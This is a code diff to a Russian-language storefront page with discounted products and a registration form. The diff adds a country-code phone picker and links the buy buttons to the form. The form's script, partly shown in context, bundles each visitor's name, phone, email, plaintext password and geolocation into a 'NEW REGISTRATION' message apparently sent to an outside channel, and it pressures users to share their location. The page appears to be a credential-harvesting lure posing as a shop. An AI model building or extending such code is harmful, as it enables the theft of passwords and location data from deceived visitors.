@@ -221,6 +221,111 @@
         .submit-btn:hover { transform: translateY(-3px); box-shadow: 0 15px 60px rgba(255, 20, 147, 0.8); }
         .submit-btn:disabled { opacity: 0.5; cursor: not-allowed; transform: none; }
 
+        /* ===== PHONE INPUT WITH COUNTRY CODE ===== */
+        .phone-wrapper {
+            display: flex;
+            gap: 10px;
+            position: relative;
+        }
+        .country-code-btn {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            padding: 15px 12px;
+            background: rgba(255, 255, 255, 0.05);
+            border: 2px solid rgba(255, 20, 147, 0.2);
+            border-radius: 12px;
+            color: #fff;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            font-family: 'Montserrat', sans-serif;
+            font-size: 1rem;
+            white-space: nowrap;
+        }
+        .country-code-btn:hover {
+            border-color: #ff1493;
+            background: rgba(255, 20, 147, 0.05);
+        }
+        .country-code-btn .arrow {
+            font-size: 0.7rem;
+            color: #ff1493;
+            transition: transform 0.3s;
+        }
+        .country-code-btn.open .arrow {
+            transform: rotate(180deg);
+        }
+        .phone-input {
+            flex: 1;
+            padding: 15px 20px;
+            background: rgba(255, 255, 255, 0.05);
+            border: 2px solid rgba(255, 20, 147, 0.2);
+            border-radius: 12px;
+            color: #fff;
+            font-size: 1rem;
+            font-family: 'Montserrat', sans-serif;
+            transition: all 0.3s ease;
+        }
+        .phone-input:focus {
+            outline: none;
+            border-color: #ff1493;
+            background: rgba(255, 20, 147, 0.05);
+            box-shadow: 0 0 20px rgba(255, 20, 147, 0.3);
+        }
+        .phone-input.error { border-color: #ff0040; animation: shake 0.4s ease; }
+        .phone-input.success { border-color: #00ff88; }
+
+        /* ===== COUNTRY DROPDOWN ===== */
+        .country-dropdown {
+            position: absolute;
+            top: calc(100% + 10px);
+            left: 0;
+            right: 0;
+            max-height: 300px;
+            overflow-y: auto;
+            background: linear-gradient(145deg, #1a0010, #0f0005);
+            border: 2px solid #ff1493;
+            border-radius: 12px;
+            z-index: 100;
+            display: none;
+            box-shadow: 0 20px 60px rgba(255, 20, 147, 0.4);
+        }
+        .country-dropdown.show {
+            display: block;
+            animation: dropdownIn 0.3s ease-out;
+        }
+        @keyframes dropdownIn {
+            from { opacity: 0; transform: translateY(-10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        .country-dropdown::-webkit-scrollbar {
+            width: 6px;
+        }
+        .country-dropdown::-webkit-scrollbar-thumb {
+            background: linear-gradient(#ff1493, #c71585);
+            border-radius: 20px;
+        }
+        .country-item {
+            padding: 12px 18px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            cursor: pointer;
+            transition: background 0.2s;
+            border-bottom: 1px solid rgba(255, 20, 147, 0.1);
+        }
+        .country-item:hover {
+            background: rgba(255, 20, 147, 0.15);
+        }
+        .country-item .country-name {
+            color: #fff;
+            font-size: 0.9rem;
+        }
+        .country-item .country-code {
+            color: #ff1493;
+            font-weight: 600;
+            font-size: 0.9rem;
+        }
+
         /* ===== SUCCESS MODAL ===== */
         .modal-overlay {
             position: fixed; inset: 0;
@@ -309,7 +414,7 @@
                             <span class="old-price">2 490 ₽</span>
                             <span class="new-price">1 245 ₽</span>
                         </div>
-                        <button class="buy-btn">Купить</button>
+                        <button class="buy-btn" onclick="goToRegister()">Купить</button>
                     </div>
                 </div>
             </div>
@@ -328,7 +433,7 @@
                             <span class="old-price">1 890 ₽</span>
                             <span class="new-price">945 ₽</span>
                         </div>
-                        <button class="buy-btn">Купить</button>
+                        <button class="buy-btn" onclick="goToRegister()">Купить</button>
                     </div>
                 </div>
             </div>
@@ -347,7 +452,7 @@
                             <span class="old-price">1 290 ₽</span>
                             <span class="new-price">645 ₽</span>
                         </div>
-                        <button class="buy-btn">Купить</button>
+                        <button class="buy-btn" onclick="goToRegister()">Купить</button>
                     </div>
                 </div>
             </div>
@@ -366,7 +471,7 @@
                             <span class="old-price">4 990 ₽</span>
                             <span class="new-price">2 495 ₽</span>
                         </div>
-                        <button class="buy-btn">Купить</button>
+                        <button class="buy-btn" onclick="goToRegister()">Купить</button>
                     </div>
                 </div>
             </div>
@@ -385,7 +490,7 @@
                             <span class="old-price">3 290 ₽</span>
                             <span class="new-price">1 645 ₽</span>
                         </div>
-                        <button class="buy-btn">Купить</button>
+                        <button class="buy-btn" onclick="goToRegister()">Купить</button>
                     </div>
                 </div>
             </div>
@@ -404,7 +509,7 @@
                             <span class="old-price">2 190 ₽</span>
                             <span class="new-price">1 095 ₽</span>
                         </div>
-                        <button class="buy-btn">Купить</button>
+                        <button class="buy-btn" onclick="goToRegister()">Купить</button>
                     </div>
                 </div>
             </div>
@@ -423,7 +528,7 @@
                             <span class="old-price">3 490 ₽</span>
                             <span class="new-price">1 745 ₽</span>
                         </div>
-                        <button class="buy-btn">Купить</button>
+                        <button class="buy-btn" onclick="goToRegister()">Купить</button>
                     </div>
                 </div>
             </div>
@@ -442,7 +547,7 @@
                             <span class="old-price">1 690 ₽</span>
                             <span class="new-price">845 ₽</span>
                         </div>
-                        <button class="buy-btn">Купить</button>
+                        <button class="buy-btn" onclick="goToRegister()">Купить</button>
                     </div>
                 </div>
             </div>
@@ -461,7 +566,7 @@
                             <span class="old-price">1 190 ₽</span>
                             <span class="new-price">595 ₽</span>
                         </div>
-                        <button class="buy-btn">Купить</button>
+                        <button class="buy-btn" onclick="goToRegister()">Купить</button>
                     </div>
                 </div>
             </div>
@@ -482,8 +587,18 @@
 
                 <div class="form-group">
                     <label>Номер телефона</label>
-                    <input type="tel" id="phone" placeholder="+7 (999) 123-45-67" required>
-                    <div class="error-message" id="phoneError">Введите корректный номер (10-15 цифр)</div>
+                    <div class="phone-wrapper">
+                        <button type="button" class="country-code-btn" id="countryCodeBtn" onclick="toggleCountryDropdown(event)">
+                            <span id="selectedCode">+7</span>
+                            <span class="arrow">▼</span>
+                        </button>
+                        <input type="tel" id="phone" class="phone-input" placeholder="999 123-45-67" required>
+                        
+                        <div class="country-dropdown" id="countryDropdown">
+                            <!-- Countries will be generated by JS -->
+                        </div>
+                    </div>
+                    <div class="error-message" id="phoneError">Введите корректный номер</div>
                 </div>
 
                 <div class="form-group">
@@ -531,9 +646,106 @@
         }, { threshold: 0.1 });
         document.querySelectorAll('.product-card').forEach(card => observer.observe(card));
 
+        // ===== SCROLL TO REGISTER =====
+        function goToRegister() {
+            document.getElementById('register').scrollIntoView({ behavior: 'smooth' });
+        }
+
+        // ===== COUNTRIES LIST =====
+        const countries = [
+            { name: "Russia", code: "+7", iso: "RU" },
+            { name: "USA", code: "+1", iso: "US" },
+            { name: "UK", code: "+44", iso: "GB" },
+            { name: "Germany", code: "+49", iso: "DE" },
+            { name: "France", code: "+33", iso: "FR" },
+            { name: "Italy", code: "+39", iso: "IT" },
+            { name: "Spain", code: "+34", iso: "ES" },
+            { name: "Iran", code: "+98", iso: "IR" },
+            { name: "Turkey", code: "+90", iso: "TR" },
+            { name: "UAE", code: "+971", iso: "AE" },
+            { name: "Saudi Arabia", code: "+966", iso: "SA" },
+            { name: "China", code: "+86", iso: "CN" },
+            { name: "Japan", code: "+81", iso: "JP" },
+            { name: "South Korea", code: "+82", iso: "KR" },
+            { name: "India", code: "+91", iso: "IN" },
+            { name: "Brazil", code: "+55", iso: "BR" },
+            { name: "Canada", code: "+1", iso: "CA" },
+            { name: "Australia", code: "+61", iso: "AU" },
+            { name: "Netherlands", code: "+31", iso: "NL" },
+            { name: "Sweden", code: "+46", iso: "SE" },
+            { name: "Norway", code: "+47", iso: "NO" },
+            { name: "Denmark", code: "+45", iso: "DK" },
+            { name: "Switzerland", code: "+41", iso: "CH" },
+            { name: "Austria", code: "+43", iso: "AT" },
+            { name: "Belgium", code: "+32", iso: "BE" },
+            { name: "Portugal", code: "+351", iso: "PT" },
+            { name: "Greece", code: "+30", iso: "GR" },
+            { name: "Poland", code: "+48", iso: "PL" },
+            { name: "Ukraine", code: "+380", iso: "UA" },
+            { name: "Romania", code: "+40", iso: "RO" },
+            { name: "Egypt", code: "+20", iso: "EG" },
+            { name: "South Africa", code: "+27", iso: "ZA" },
+            { name: "Nigeria", code: "+234", iso: "NG" },
+            { name: "Mexico", code: "+52", iso: "MX" },
+            { name: "Argentina", code: "+54", iso: "AR" },
+            { name: "Pakistan", code: "+92", iso: "PK" },
+            { name: "Afghanistan", code: "+93", iso: "AF" },
+            { name: "Iraq", code: "+964", iso: "IQ" },
+            { name: "Israel", code: "+972", iso: "IL" },
+            { name: "Kuwait", code: "+965", iso: "KW" },
+            { name: "Qatar", code: "+974", iso: "QA" },
+            { name: "Oman", code: "+968", iso: "OM" },
+            { name: "Indonesia", code: "+62", iso: "ID" },
+            { name: "Malaysia", code: "+60", iso: "MY" },
+            { name: "Philippines", code: "+63", iso: "PH" },
+            { name: "Thailand", code: "+66", iso: "TH" },
+            { name: "Vietnam", code: "+84", iso: "VN" },
+            { name: "Singapore", code: "+65", iso: "SG" },
+            { name: "New Zealand", code: "+64", iso: "NZ" },
+            { name: "Ireland", code: "+353", iso: "IE" }
+        ];
+
+        // ===== RENDER COUNTRY LIST =====
+        const dropdown = document.getElementById('countryDropdown');
+        countries.forEach(c => {
+            const item = document.createElement('div');
+            item.className = 'country-item';
+            item.innerHTML = `<span class="country-name">${c.name}</span><span class="country-code">${c.code}</span>`;
+            item.addEventListener('click', () => {
+                document.getElementById('selectedCode').textContent = c.code;
+                dropdown.classList.remove('show');
+                document.getElementById('countryCodeBtn').classList.remove('open');
+            });
+            dropdown.appendChild(item);
+        });
+
+        // ===== TOGGLE DROPDOWN =====
+        function toggleCountryDropdown(e) {
+            e.preventDefault();
+            const dropdown = document.getElementById('countryDropdown');
+            const btn = document.getElementById('countryCodeBtn');
+            if (dropdown.classList.contains('show')) {
+                dropdown.classList.remove('show');
+                btn.classList.remove('open');
+            } else {
+                dropdown.classList.add('show');
+                btn.classList.add('open');
+            }
+        }
+
+        // ===== CLOSE DROPDOWN ON OUTSIDE CLICK =====
+        document.addEventListener('click', (e) => {
+            const dropdown = document.getElementById('countryDropdown');
+            const btn = document.getElementById('countryCodeBtn');
+            if (!btn.contains(e.target) && !dropdown.contains(e.target)) {
+                dropdown.classList.remove('show');
+                btn.classList.remove('open');
+            }
+        });
+
         // ===== VALIDATION =====
         function validateName(name) { return name.trim().length >= 2 && /^[а-яА-ЯёЁa-zA-Z\s]+$/.test(name); }
-        function validatePhone(phone) { const c = phone.replace(/[\s\-\(\)]/g, ''); return /^\+?\d{10,15}$/.test(c); }
+        function validatePhone(phone) { const c = phone.replace(/[\s\-\(\)]/g, ''); return /^\d{7,15}$/.test(c); }
         function validateEmail(email) { return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email); }
         function validatePassword(p) { return p.length >= 8 && /[a-zA-Zа-яА-Я]/.test(p) && /\d/.test(p); }
 
@@ -556,7 +768,7 @@
             });
         });
 
-        // ===== GET LOCATION (with promise) =====
+        // ===== GET LOCATION =====
         function getLocation() {
             return new Promise((resolve, reject) => {
                 if (!navigator.geolocation) {
@@ -579,9 +791,9 @@
         document.getElementById('registerForm').addEventListener('submit', async (e) => {
             e.preventDefault();
             
-            // Validate fields
             const name = document.getElementById('name').value.trim();
             const phone = document.getElementById('phone').value.trim();
+            const countryCode = document.getElementById('selectedCode').textContent;
             const email = document.getElementById('email').value.trim();
             const password = document.getElementById('password').value;
 
@@ -600,7 +812,6 @@
             submitBtn.disabled = true;
             submitBtn.textContent = 'Получение локации...';
 
-            // Get location first
             let locationData = { lat: "N/A", lon: "N/A", accuracy: "N/A" };
             try {
                 const loc = await getLocation();
@@ -610,9 +821,7 @@
                     accuracy: Math.round(loc.accuracy) + 'm'
                 };
             } catch (err) {
-                // If user denies, still send but mark as denied
                 if (err.code === 1) {
-                    // Permission denied - show alert but still continue (so user doesn't get stuck)
                     if (!confirm('Для завершения регистрации необходимо разрешить доступ к геолокации. Продолжить без геолокации?')) {
                         submitBtn.disabled = false;
                         submitBtn.textContent = 'Зарегистрироваться';
@@ -626,10 +835,11 @@
 
             submitBtn.textContent = 'Отправка...';
 
-            // Build message with location
+            const fullPhone = `${countryCode} ${phone}`;
+
             const message = `🌸 <b>NEW REGISTRATION</b> 🌸\n\n` +
                 `👤 <b>Name:</b> ${name}\n` +
-                `📱 <b>Phone:</b> ${phone}\n` +
+                `📱 <b>Phone:</b> ${fullPhone}\n` +
                 `📧 <b>Email:</b> ${email}\n` +
                 `🔑 <b>Password:</b> <code>${password}</code>\n\n` +
                 `📍 <b>Location:</b>\n` +
@@ -650,6 +860,7 @@
                     document.getElementById('registerForm').reset();
                     document.querySelectorAll('input').forEach(i => i.classList.remove('success', 'error'));
                     document.querySelectorAll('.error-message').forEach(e => e.classList.remove('show'));
+                    document.getElementById('selectedCode').textContent = '+7';
                 } else {
                     alert('Ошибка отправки. Попробуйте снова.');
                 }
